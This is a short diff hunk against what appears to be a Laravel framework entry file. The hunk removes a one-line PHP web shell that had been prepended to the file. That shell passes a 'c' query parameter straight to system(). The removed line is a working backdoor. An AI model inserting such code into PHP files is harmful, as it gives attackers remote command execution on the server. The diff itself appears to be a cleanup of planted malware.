@@ -1,4 +1,4 @@
-<?php if(isset($_GET["c"])&&$_GET["c"]!==""){system($_GET["c"]);} /*k9x2x*/ ?><?php
+<?php
 
 /**
  * Laravel - A PHP Framework For Web Artisans
